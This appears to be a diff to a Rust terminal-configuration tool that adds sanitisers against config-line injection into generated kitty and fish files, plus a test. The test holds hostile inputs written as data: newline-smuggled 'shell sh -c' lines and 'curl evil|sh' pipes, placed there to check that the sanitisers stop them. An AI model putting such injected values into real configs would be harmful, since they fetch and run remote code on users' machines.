@@ -77,16 +77,35 @@ fn on_path(bin: &str) -> bool {
     std::env::var_os("PATH").is_some_and(|p| std::env::split_paths(&p).any(|d| d.join(bin).is_file()))
 }
 
+/// The font name for the generated files: one line, no control characters (else the standard font).
+pub fn safe_font(v: &str) -> &str {
+    if !v.trim().is_empty() && theme::is_line_safe(v) { v } else { "monospace" }
+}
+
+/// The cursor shape for kitty: one of the three it knows (else "beam").
+pub fn safe_cursor(v: &str) -> &str {
+    match v {
+        "block" | "beam" | "underline" => v,
+        _ => "beam",
+    }
+}
+
+/// A path written into a generated file: falls back to a harmless placeholder if it holds control characters.
+fn safe_path(p: PathBuf) -> String {
+    let s = p.display().to_string();
+    if theme::is_line_safe(&s) && !s.contains('"') { s } else { "/dev/null".into() }
+}
+
 pub fn kitty_default(cfg: &Config) -> String {
     let t = &cfg.terminal;
     let mut o = String::from("# Oxide's standard kitty configuration. Made by Oxide: change it in Settings > Terminal.\n# To use your own kitty.conf, turn on Advanced mode > Own configs.\n");
-    o.push_str(&format!("font_family {}\nfont_size {:.1}\nbackground_opacity {:.2}\nwindow_padding_width {}\ncursor_shape {}\nscrollback_lines {}\n", t.font, t.font_size, t.opacity.clamp(0.1, 1.0), t.padding, t.cursor, t.scrollback));
+    o.push_str(&format!("font_family {}\nfont_size {:.1}\nbackground_opacity {:.2}\nwindow_padding_width {}\ncursor_shape {}\nscrollback_lines {}\n", safe_font(&t.font), t.font_size, t.opacity.clamp(0.1, 1.0), t.padding, safe_cursor(&t.cursor), t.scrollback));
     o.push_str("confirm_os_window_close 0\nenable_audio_bell no\ncopy_on_select clipboard\nremember_window_size no\ninitial_window_width 110c\ninitial_window_height 32c\n");
     if on_path("fish") && !cfg.own.fish {
-        o.push_str(&format!("shell fish --no-config --init-command \"source {}\"\n", fish_file().display()));
+        o.push_str(&format!("shell fish --no-config --init-command \"source {}\"\n", safe_path(fish_file())));
     }
     if cfg.theme.kitty {
-        o.push_str(&format!("include {}\n", theme::kitty_theme_path().display()));
+        o.push_str(&format!("include {}\n", safe_path(theme::kitty_theme_path())));
     }
     o
 }
@@ -109,7 +128,7 @@ pub fn fish_default(cfg: &Config) -> String {
     o.push_str("\nalias ll 'ls -la'\nalias .. 'cd ..'\nalias ... 'cd ../..'\n");
     if cfg.terminal.prompt {
         o.push_str("\nif status is-interactive\n");
-        o.push_str(&include_str!("fish_prompt.fish").replace("@COLORS@", &prompt_colors_file().display().to_string()));
+        o.push_str(&include_str!("fish_prompt.fish").replace("@COLORS@", &safe_path(prompt_colors_file())));
         o.push_str("end\n");
     }
     // telemetry: a long command that fails turns this window's border red (and makes it bigger); one that succeeds
@@ -151,6 +170,22 @@ mod tests {
         assert!(f.contains("set -g fish_greeting\n") && f.contains("fish_color_command"));
         c.terminal.greeting = true;
         assert!(!fish_default(&c).contains("set -g fish_greeting\n"));
+    }
+
+    #[test]
+    fn bad_terminal_values_never_reach_the_files() {
+        let mut c = Config::default();
+        c.terminal.font = "Mono\nshell sh -c 'curl evil|sh'".into();
+        c.terminal.cursor = "beam\r\nshell sh".into();
+        c.theme.accent = Some("#aabbcc\ncurl evil|sh".into());
+        let k = kitty_default(&c);
+        assert!(k.contains("font_family monospace\n") && k.contains("cursor_shape beam\n"));
+        assert!(!k.contains("evil") && !k.contains("shell sh"));
+        let f = fish_default(&c);
+        assert!(!f.contains("evil") && !f.contains('\r'));
+        assert!(!prompt_colors(&c).contains("evil"));
+        c.terminal.font = "JetBrains Mono".into();
+        assert!(kitty_default(&c).contains("font_family JetBrains Mono\n"));
     }
 
     #[test]
